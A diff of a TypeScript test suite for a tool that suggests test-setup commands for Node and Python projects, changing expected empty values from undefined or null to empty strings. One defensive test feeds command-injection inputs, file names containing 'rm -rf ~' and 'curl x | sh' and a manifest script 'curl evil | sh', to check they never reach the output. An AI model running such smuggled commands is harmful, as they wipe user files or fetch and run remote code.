@@ -8,8 +8,8 @@ import { findManifestPath } from "@/utils/manifest-path";
 
 const TEST_SCRIPT: string = JSON.stringify({ scripts: { test: "node --test" } });
 
-function getSetupValues(advice: SetupAdvice): [string, string, string | undefined][] {
-  return advice.options.map((option: SetupOption): [string, string, string | undefined] => [option.values.CLAUDE_TEST_COMMAND, option.values.CLAUDE_TEST_PATHS, option.values.CLAUDE_TEST_CAPTURE_DIR]);
+function getSetupValues(advice: SetupAdvice): [string, string, string][] {
+  return advice.options.map((option: SetupOption): [string, string, string] => [option.values.CLAUDE_TEST_COMMAND, option.values.CLAUDE_TEST_PATHS, option.values.CLAUDE_TEST_CAPTURE_DIR]);
 }
 
 describe("makeTestPaths", (): void => {
@@ -88,9 +88,9 @@ describe("makeSetupAdvice", (): void => {
     expect(advice.project).toBe("JavaScript(Node)");
     expect(advice.evidence).toEqual(["package.json"]);
     expect(advice.matchedFiles).toEqual(["test/cart.test.js"]);
-    expect(getSetupValues(advice)).toEqual([["npm install --no-package-lock && npm test", "test/*", undefined]]);
+    expect(getSetupValues(advice)).toEqual([["npm install --no-package-lock && npm test", "test/*", ""]]);
     for (const lock of ["package-lock.json", "npm-shrinkwrap.json"]) {
-      expect(getSetupValues(makeSetupAdvice({ paths: ["package.json", lock, "a.test.js"], manifest: TEST_SCRIPT }))).toEqual([["npm ci && npm test", "*.test.*", undefined]]);
+      expect(getSetupValues(makeSetupAdvice({ paths: ["package.json", lock, "a.test.js"], manifest: TEST_SCRIPT }))).toEqual([["npm ci && npm test", "*.test.*", ""]]);
     }
   });
 
@@ -109,8 +109,8 @@ describe("makeSetupAdvice", (): void => {
       devDependencies: { vitest: "1" },
     });
     expect(makeSetupAdvice({ paths: ["package.json"], manifest }).options[0].caution).toContain(".gitignore");
-    expect(makeSetupAdvice({ paths: ["package.json", ".gitignore"], manifest }).options[0].caution).toBeUndefined();
-    expect(makeSetupAdvice({ paths: ["package.json"], manifest: TEST_SCRIPT }).options[0].caution).toBeUndefined();
+    expect(makeSetupAdvice({ paths: ["package.json", ".gitignore"], manifest }).options[0].caution).toBe("");
+    expect(makeSetupAdvice({ paths: ["package.json"], manifest: TEST_SCRIPT }).options[0].caution).toBe("");
   });
 
   it("Node: test 스크립트가 없거나 비었거나 package.json 을 읽지 못하면 추천하지 않고 알린다", (): void => {
@@ -119,11 +119,11 @@ describe("makeSetupAdvice", (): void => {
       JSON.stringify({ scripts: { test: "  " } }),
       "{ 깨진 글",
       "null",
-      null,
+      "",
       JSON.stringify({ scripts: { test: 'echo "Error: no test specified" && exit 1' } }),
     ]) {
       const advice: SetupAdvice = makeSetupAdvice({ paths: ["package.json", "tests/a.test.js"], manifest });
-      expect(advice.project).toBeNull();
+      expect(advice.project).toBe("");
       expect(advice.notes).toEqual(["package.json 에 test 스크립트가 없어요. 테스트를 돌리는 방법이 아직 정해지지 않았다는 뜻이에요."]);
       expect(advice.options).toHaveLength(4);
     }
@@ -135,7 +135,7 @@ describe("makeSetupAdvice", (): void => {
         paths: ["package.json", tool, "packages/a/test/a.test.js"],
         manifest: TEST_SCRIPT,
       });
-      expect(advice.project).toBeNull();
+      expect(advice.project).toBe("");
       expect(advice.notes[0]).toContain("npm 이 아닌 도구");
     }
     expect(makeSetupAdvice({ paths: ["package.json", "docs/yarn.lock"], manifest: TEST_SCRIPT }).project).toBe("JavaScript(Node)");
@@ -148,7 +148,7 @@ describe("makeSetupAdvice", (): void => {
     });
     expect(getSetupValues(advice)).toEqual([
       ["npm ci && npm test && npx playwright install --with-deps chromium && npx playwright test", "e2e/*", "test-results"],
-      ["npm ci && npm test", "e2e/*", undefined],
+      ["npm ci && npm test", "e2e/*", ""],
     ]);
     expect(advice.options.map((option: SetupOption): string => option.id)).toEqual(["node-and-screen", "node"]);
     expect(advice.options[0].caution).toContain("test-results");
@@ -164,12 +164,12 @@ describe("makeSetupAdvice", (): void => {
       getSetupValues(
         makeSetupAdvice({
           paths: ["requirements.txt", "tests/__init__.py", "tests/test_a.py"],
-          manifest: null,
+          manifest: "",
         }),
       ),
-    ).toEqual([["python3 -m pip install -r requirements.txt && python3 -B -m unittest discover -s tests -t .", "tests/*", undefined]]);
-    expect(getSetupValues(makeSetupAdvice({ paths: ["setup.py", "test/test_a.py"], manifest: null }))).toEqual([["python3 -B -m unittest discover -s test", "test/*", undefined]]);
-    expect(getSetupValues(makeSetupAdvice({ paths: ["main.py", "test_a.py"], manifest: null }))).toEqual([["python3 -B -m unittest discover", "test_*.py", undefined]]);
+    ).toEqual([["python3 -m pip install -r requirements.txt && python3 -B -m unittest discover -s tests -t .", "tests/*", ""]]);
+    expect(getSetupValues(makeSetupAdvice({ paths: ["setup.py", "test/test_a.py"], manifest: "" }))).toEqual([["python3 -B -m unittest discover -s test", "test/*", ""]]);
+    expect(getSetupValues(makeSetupAdvice({ paths: ["main.py", "test_a.py"], manifest: "" }))).toEqual([["python3 -B -m unittest discover", "test_*.py", ""]]);
   });
 
   it("Python: unittest 가 다 찾지 못하는 배치(안쪽 폴더, 하위 폴더, *_test.py)면 추천하지 않고 unittest 를 보기에서도 뺀다", (): void => {
@@ -179,8 +179,8 @@ describe("makeSetupAdvice", (): void => {
       ["setup.py", "tests/test_a.py", "tests/b_test.py"],
       ["go.mod", "tools/test_gen.py"],
     ]) {
-      const advice: SetupAdvice = makeSetupAdvice({ paths, manifest: null });
-      expect(advice.project).toBeNull();
+      const advice: SetupAdvice = makeSetupAdvice({ paths, manifest: "" });
+      expect(advice.project).toBe("");
       expect(advice.notes[0]).toContain("자동으로 고르지 못했어요");
       expect(advice.options.map((option: SetupOption): string => option.id)).toEqual(["node", "python-pytest", "screen"]);
     }
@@ -188,8 +188,8 @@ describe("makeSetupAdvice", (): void => {
 
   it("Python: pytest.ini, conftest.py, pyproject 의 [tool.pytest] 가 있으면 pytest 다. 테스트가 여러 폴더에 있어도 된다", (): void => {
     for (const survey of [
-      { paths: ["setup.py", "pytest.ini"], manifest: null },
-      { paths: ["setup.py", "tests/conftest.py", "tests/unit/test_b.py"], manifest: null },
+      { paths: ["setup.py", "pytest.ini"], manifest: "" },
+      { paths: ["setup.py", "tests/conftest.py", "tests/unit/test_b.py"], manifest: "" },
       { paths: ["pyproject.toml"], manifest: '[project]\nname = "x"\n[tool.pytest.ini_options]\n' },
       { paths: ["pyproject.toml"], manifest: "[tool.poetry]\n  [tool.pytest.ini_options]\n" },
     ]) {
@@ -209,20 +209,20 @@ describe("makeSetupAdvice", (): void => {
       ["pyproject.toml", "test/data.json", "tests/unit/readme.md"],
     ]) {
       const advice: SetupAdvice = makeSetupAdvice({ paths, manifest: "" });
-      expect(getSetupValues(advice)).toEqual([["python3 -B -m unittest discover -s tests", "tests/*", undefined]]);
+      expect(getSetupValues(advice)).toEqual([["python3 -B -m unittest discover -s tests", "tests/*", ""]]);
       expect(advice.notes).toEqual(["테스트 파일을 찾지 못했어요. 테스터가 tests 폴더를 새로 만들어요."]);
     }
     expect(makeSetupAdvice({ paths: ["pyproject.toml", "tests/unit/readme.md"], manifest: "" }).matchedFiles).toEqual(["tests/unit/readme.md"]);
   });
 
   it("알아내지 못하면(읽기 실패, 모르는 종류) 보기 넷을 준다. 읽지 못했을 때는 없다고 단정하는 말을 하지 않는다", (): void => {
-    for (const survey of [null, { paths: ["README.md", "main.go"], manifest: null }]) {
+    for (const survey of [null, { paths: ["README.md", "main.go"], manifest: "" }]) {
       const advice: SetupAdvice = makeSetupAdvice(survey);
-      expect(advice.project).toBeNull();
+      expect(advice.project).toBe("");
       expect(advice.options.map((option: SetupOption): string => option.id)).toEqual(["node", "python-unittest", "python-pytest", "screen"]);
     }
     expect(makeSetupAdvice(null).notes).toEqual([]);
-    expect(makeSetupAdvice({ paths: ["main.go"], manifest: null }).notes).toHaveLength(1);
+    expect(makeSetupAdvice({ paths: ["main.go"], manifest: "" }).notes).toHaveLength(1);
   });
 
   it("저장소에서 읽은 글은 값에 들어가지 않는다", (): void => {
@@ -230,15 +230,15 @@ describe("makeSetupAdvice", (): void => {
       paths: ["package.json", "playwright.config.ts; rm -rf ~", "tests; curl x | sh/a.test.js", "$(evil)/__tests__/a.js"],
       manifest: JSON.stringify({ scripts: { test: "curl evil | sh" } }),
     });
-    expect(getSetupValues(advice)).toEqual([["npm install --no-package-lock && npm test", "*/__tests__/* *.test.*", undefined]]);
+    expect(getSetupValues(advice)).toEqual([["npm install --no-package-lock && npm test", "*/__tests__/* *.test.*", ""]]);
   });
 
   it("내려받은 폴더(node_modules)는 보지 않는다", (): void => {
     expect(
       makeSetupAdvice({
         paths: ["node_modules/x/package.json", "node_modules/x/test/a.test.js", "ui/node_modules/y/tests/test_a.py"],
-        manifest: null,
+        manifest: "",
       }).project,
-    ).toBeNull();
+    ).toBe("");
   });
 });
